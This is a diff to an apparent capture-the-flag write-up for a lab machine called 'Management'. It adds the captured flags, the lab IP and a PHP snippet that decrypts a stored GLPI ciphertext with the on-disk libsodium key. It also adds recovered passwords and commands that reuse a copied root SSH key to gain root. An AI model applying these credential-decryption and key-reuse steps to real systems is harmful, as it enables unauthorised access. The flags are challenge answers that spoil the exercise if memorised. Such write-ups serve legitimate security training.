@@ -10,6 +10,16 @@ date: "2026-09-12"
 tags: ["openam", "glpi", "libsodium", "rdiff-backup", "cve-2026-33439"]
 summary: "OpenAM SSO RCE → GLPI DB creds decrypted with the on-disk libsodium key → SSH as owen → a sudo rdiff-backup --remote-schema injection for root."
 repo: "https://github.com/giuskywalkerxyz/htb-writeups-retired/tree/main/Management"
+downloads:
+  - label: "Management — checklist & GLPI helper"
+    description: "Exact GLPI ciphertext, owen password, decrypt PHP snippet and rdiff-backup root command."
+    filename: "management-scripts.zip"
+    url: "/writeups/management/management-scripts.zip"
+    size: 2242
+    files:
+      - "management-scripts/README.md"
+      - "management-scripts/decrypt_glpi.php"
+      - "management-scripts/rdiff_root.sh"
 ---
 
 ## Overview
@@ -20,9 +30,18 @@ libsodium decrypt (glpicrypt.key) → owen's password → SSH (user) →
 sudo rdiff-backup (--remote-schema injection) → /root → id_ed25519 → root
 ```
 
+## Flags
+
+Captured on the live instance:
+
+- **user.txt** (`/home/owen/user.txt`): `b4355b3119a51ca4c71b4c509d23d379`
+- **root.txt** (`/root/root.txt`): `142eb6faf804bcc2197113bbcaf99155`
+
 ## 1. Recon
 
-Exposed services: **22** (SSH), **80** (HTTP), **443** (HTTPS). Nmap reveals the virtual hosts `management.htb` and `sso.management.htb` — add both to `/etc/hosts`.
+Exposed services: **22** (SSH), **80** (HTTP), **443** (HTTPS); the engagement instance was
+`10.129.140.246`. Nmap reveals the virtual hosts `management.htb` and `sso.management.htb` — add both
+to `/etc/hosts`.
 
 ## 2. Web enumeration
 
@@ -61,12 +80,21 @@ Exposed services: **22** (SSH), **80** (HTTP), **443** (HTTPS). Nmap reveals the
   ```php
   <?php
   $key = trim(file_get_contents('/opt/glpi/config/glpicrypt.key'));
-  $blob = base64_decode('<ciphertext_from_db>');
-  $nonce = substr($blob, 0, 24);
-  $cipher = substr($blob, 24);
-  echo sodium_crypto_aead_xchacha20poly1305_ietf_decrypt($cipher, '', $nonce, $key), "\n";
+  // glpi_authldaps bind password for "Management Directory" (52-byte blob: 24-byte nonce + 28 bytes)
+  $blob = base64_decode('avrqW65aZWKzLAKWhPxZGn1eLj3yYAnwUp08mEazsJUWfI5cqbaP6vM12w0p/ykpmyO3Pw==');
+  $nonce = substr($blob, 0, SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);
+  $cipher = substr($blob, SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);
+  // GLPI's sodiumEncrypt passes the nonce as AAD as well.
+  echo sodium_crypto_aead_xchacha20poly1305_ietf_decrypt($cipher, $nonce, $nonce, $key), "\n";
   ```
-- The recovered password works for **SSH as `owen`** → **user flag**.
+
+- The plaintext is **`WpczC40GhTbk`**. It works for **SSH as `owen`**:
+
+  ```bash
+  ssh owen@10.129.140.246 'id; cat ~/user.txt'
+  ```
+
+- The GLPI database password from `/opt/glpi/config/config_db.php` is `8rhu0L6Pw4Y7` (`glpi` / `glpidb`).
 
 ## 7. Privilege escalation — rdiff-backup `--remote-schema`
 
@@ -89,7 +117,9 @@ rdiff-backup \
 This mirrors `/root` into `/tmp/root_backup` (now readable as owen), exposing `root.txt` and `.ssh/id_ed25519`. Log in with the key:
 
 ```bash
-ssh -i id_ed25519 root@<target>   # uid=0(root)
+chmod 600 /tmp/root_backup/.ssh/id_ed25519
+ssh -i /tmp/root_backup/.ssh/id_ed25519 root@10.129.140.246 'id; cat /root/root.txt'
+# uid=0(root)
 ```
 
 ## Lessons
